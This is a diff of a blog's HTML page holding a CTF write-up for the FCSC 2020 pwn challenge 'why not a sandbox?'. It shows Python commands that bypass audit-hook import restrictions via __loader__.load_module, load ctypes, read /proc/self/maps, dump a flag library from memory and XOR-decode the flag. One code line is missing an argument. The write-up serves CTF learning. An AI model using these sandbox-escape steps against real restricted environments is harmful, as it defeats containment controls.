@@ -1,3 +1,4 @@
+<!-- heavily inspired by tmp0ut, un1fuzz -->
 <!DOCTYPE html>
 <html lang="en">
 <head>
@@ -5,466 +6,10 @@
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>FCSC 2020 - why not a sandbox? | Achilla</title>
     
-    <meta name="description" content="FCSC 2020 - pwn - why not a sandbox? - medium">
+    <meta name="description" content="    ~ FCSC 2020 - why not a sandbox? ~">
     <link rel="stylesheet" href="/assets/css/style.css">
 </head>
 <body id="top">
-    <div class="scanlines" aria-hidden="true"></div>
-    <div class="wisp wisp-left" aria-hidden="true">
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 41%; animation-delay: -11s; animation-duration: 14s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 86%; animation-delay: -5s; animation-duration: 17s;">*</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 23%; animation-delay: -16s; animation-duration: 13s;">+</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 81%; animation-delay: -10s; animation-duration: 16s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 5%; animation-delay: -4s; animation-duration: 12s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 76%; animation-delay: -15s; animation-duration: 15s;">*</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 79%; animation-delay: -9s; animation-duration: 11s;">+</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 71%; animation-delay: -3s; animation-duration: 14s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 61%; animation-delay: -14s; animation-duration: 17s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 66%; animation-delay: -8s; animation-duration: 13s;">*</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 43%; animation-delay: -2s; animation-duration: 16s;">+</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 87%; animation-delay: -13s; animation-duration: 12s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 25%; animation-delay: -7s; animation-duration: 15s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 82%; animation-delay: -1s; animation-duration: 11s;">*</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 7%; animation-delay: -12s; animation-duration: 14s;">+</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 77%; animation-delay: -6s; animation-duration: 17s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 81%; animation-delay: -0s; animation-duration: 13s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 72%; animation-delay: -11s; animation-duration: 16s;">*</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 63%; animation-delay: -5s; animation-duration: 12s;">+</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 67%; animation-delay: -16s; animation-duration: 15s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 45%; animation-delay: -10s; animation-duration: 11s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 87%; animation-delay: -4s; animation-duration: 14s;">*</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 27%; animation-delay: -15s; animation-duration: 17s;">+</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 82%; animation-delay: -9s; animation-duration: 13s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 9%; animation-delay: -3s; animation-duration: 16s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 77%; animation-delay: -14s; animation-duration: 12s;">*</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 83%; animation-delay: -8s; animation-duration: 15s;">+</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 72%; animation-delay: -2s; animation-duration: 11s;">·</span>
-        
-    </div>
-    <div class="wisp wisp-right" aria-hidden="true">
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 41%; animation-delay: -9s; animation-duration: 15s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 25%; animation-delay: -18s; animation-duration: 12s;">*</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 23%; animation-delay: -8s; animation-duration: 17s;">+</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 20%; animation-delay: -17s; animation-duration: 14s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 5%; animation-delay: -7s; animation-duration: 11s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 15%; animation-delay: -16s; animation-duration: 16s;">*</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 79%; animation-delay: -6s; animation-duration: 13s;">+</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 10%; animation-delay: -15s; animation-duration: 10s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 61%; animation-delay: -5s; animation-duration: 15s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 5%; animation-delay: -14s; animation-duration: 12s;">*</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 43%; animation-delay: -4s; animation-duration: 17s;">+</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 26%; animation-delay: -13s; animation-duration: 14s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 25%; animation-delay: -3s; animation-duration: 11s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 21%; animation-delay: -12s; animation-duration: 16s;">*</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 7%; animation-delay: -2s; animation-duration: 13s;">+</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 16%; animation-delay: -11s; animation-duration: 10s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 81%; animation-delay: -1s; animation-duration: 15s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 11%; animation-delay: -10s; animation-duration: 12s;">*</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 63%; animation-delay: -0s; animation-duration: 17s;">+</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 6%; animation-delay: -9s; animation-duration: 14s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 45%; animation-delay: -18s; animation-duration: 11s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 26%; animation-delay: -8s; animation-duration: 16s;">*</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 27%; animation-delay: -17s; animation-duration: 13s;">+</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 21%; animation-delay: -7s; animation-duration: 10s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 9%; animation-delay: -16s; animation-duration: 15s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 16%; animation-delay: -6s; animation-duration: 12s;">*</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 83%; animation-delay: -15s; animation-duration: 17s;">+</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 11%; animation-delay: -5s; animation-duration: 14s;">·</span>
-        
-    </div>
-
     <div class="terminal">
         <div class="nav">
             <a href="/">[Main]</a>
@@ -474,27 +19,32 @@
         </div>
 
         
-        
-        
-        
-        
-        
-        <pre class="ascii-frame">+------------------------------------------------------------------+
-|                                                                  |
-|            <span class="glitch-heading">ACHILLA :: FCSC 2020 - WHY NOT A SANDBOX?</span>             |
-|                                                                  |
-|  LOGGED: 2026-08-24                                              |
-|                                                                  |
-+------------------------------------------------------------------+</pre>
-
-        
-        
-        <div class="post-tags">
-            <span class="tag">[x86-64]</span><span class="tag">[python]</span><span class="tag">[jail]</span>
+        <div class="ascii-frame">
+            <div class="frame-title">FCSC 2020 - WHY NOT A SANDBOX?</div>
+            <div class="frame-rule">====================</div>
         </div>
         
+        
+        <div class="frame-meta">
+            
+            
+            <div>2026-08-24 <span class="category">[PWN]</span> <span class="difficulty">[MEDIUM]</span> <span class="tag">[x86-64]</span> <span class="tag">[python]</span> <span class="tag">[jail]</span></div>
+            
+        </div>
+        
+
+        
         <div class="prose">
-            <h2 id="fcsc-2020---pwn---why-not-a-sandbox---medium">FCSC 2020 - pwn - why not a sandbox? - medium</h2>
+            <pre class="article-toc">
+    ~ FCSC 2020 - why not a sandbox? ~
+
+    <span class="toc-rule">--[ Table of contents</span>
+      <span class="toc-num">1</span> - <a href="#audit-hooks-and-audit-events">Audit hooks and Audit events</a>
+      <span class="toc-num">2</span> - <a href="#smuggling-disallowed-libraries">Smuggling disallowed libraries</a>
+      <span class="toc-num">3</span> - <a href="#reading-procselfmaps">Reading /proc/self/maps</a>
+      <span class="toc-num">4</span> - <a href="#retrieving-the-flag">Retrieving the flag</a>
+    <span class="toc-rule">~.~.~.~.~.~.~.~.~.~.~.~.~.~.~.~.~.~.~</span>
+</pre>
 
 <p>Source code is not provided in this challenge, but we can quickly tell that we are dealing with a python shell sandbox</p>
 
@@ -504,7 +54,9 @@ Python 3.8.2 (default, Apr  1 2020, 15:52:55)
 &gt;&gt;&gt;
 </code></pre></div></div>
 
-<p>standard imports and allowed functoons are heavily restricted in this challenge using audit hooks:</p>
+<h3 id="audit-hooks-and-audit-events">Audit hooks and Audit events</h3>
+
+<p>Standard imports and allowed functions are heavily restricted in this challenge using audit hooks:</p>
 
 <div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>&gt;&gt;&gt; import os
 Exception ignored in audit hook:
@@ -523,14 +75,16 @@ Exception: Action interdite
 &gt;&gt;&gt;
 </code></pre></div></div>
 
-<p>audit events are broadcasted by the interpreter when a high impact command is about to be executed</p>
+<p>Audit events are broadcasted by the interpreter when a high impact command is about to be executed</p>
 
-<p>audit hooks are custom functions that listen for audit events
+<p>Audit hooks are custom functions that listen for audit events
 and depending on what the author wants to do, raise exceptions</p>
 
-<p>audit hooks are embedded in the CPython library that can intercept the commands before they are executed</p>
+<p>Audit hooks are embedded in the CPython library that can intercept the commands before they are executed</p>
 
-<p>after extensive research i found a way to bypass traditional imports and smuggle any library i wanted (ctypes was not blocked)</p>
+<h3 id="smuggling-disallowed-libraries">Smuggling disallowed libraries</h3>
+
+<p>After some searching i found a way to bypass traditional imports and smuggle any library i wanted (ctypes was not blocked)</p>
 
 <div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>&gt;&gt;&gt; _import = __loader__.load_module
 &gt;&gt;&gt; codecs = _import('codecs')
@@ -538,7 +92,9 @@ and depending on what the author wants to do, raise exceptions</p>
 &gt;&gt;&gt; import ctypes
 </code></pre></div></div>
 
-<p>the codecs library of python has an open function which was apparently not blacklisted so we used it to read /proc/self/maps to leak the current process’ binary names and address space</p>
+<h3 id="reading-procselfmaps">Reading /proc/self/maps</h3>
+
+<p>The codecs library of python has an open function which was apparently not blacklisted so we used it to read /proc/self/maps to leak the current process’ binary names and address space</p>
 
 <div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>&gt;&gt;&gt; print(codecs.open('/proc/self/maps', 'r').read())
 555eb369d000-555eb369e000 r--p 00000000 00:3a 1335551                    /app/spython
@@ -614,13 +170,17 @@ and depending on what the author wants to do, raise exceptions</p>
 &gt;&gt;&gt;
 </code></pre></div></div>
 
-<p>by looking at this we conclude that the main binary is called ‘spython’ and there is a custom dynamically linked library ‘lib_flag.so’</p>
+<h3 id="retrieving-the-flag">Retrieving the flag</h3>
+
+<p>By looking at this we conclude that the main binary is called ‘spython’ and there is a custom dynamically linked library ‘lib_flag.so’</p>
 
 <div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>libflag_dump = ctypes.string_at(, 40000)
 binascii.hexlify(libflag_dump)
 </code></pre></div></div>
 
-<p>in that binary i find the print_flag function which includes the hard coded flag xored with 0x83, doing the same xor operation again reverses the initial xor giving us the flag:</p>
+<p>In that binary i find the print_flag function which includes the hard coded flag xored with 0x83, doing the same xor operation again reverses the initial xor giving us the flag:</p>
+
+<p>~~~ solve.py ~~~</p>
 
 <div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>__int64 print_flag()
 {
@@ -671,6 +231,7 @@ print(flag.decode('utf-8'))
 
     <div class="footer">
         <a href="#top">[EOF / BACK TO TOP]</a>
+        <span>[heavily inspired by tmp0ut, un1fuzz]</span>
     </div>
 </body>
 </html>
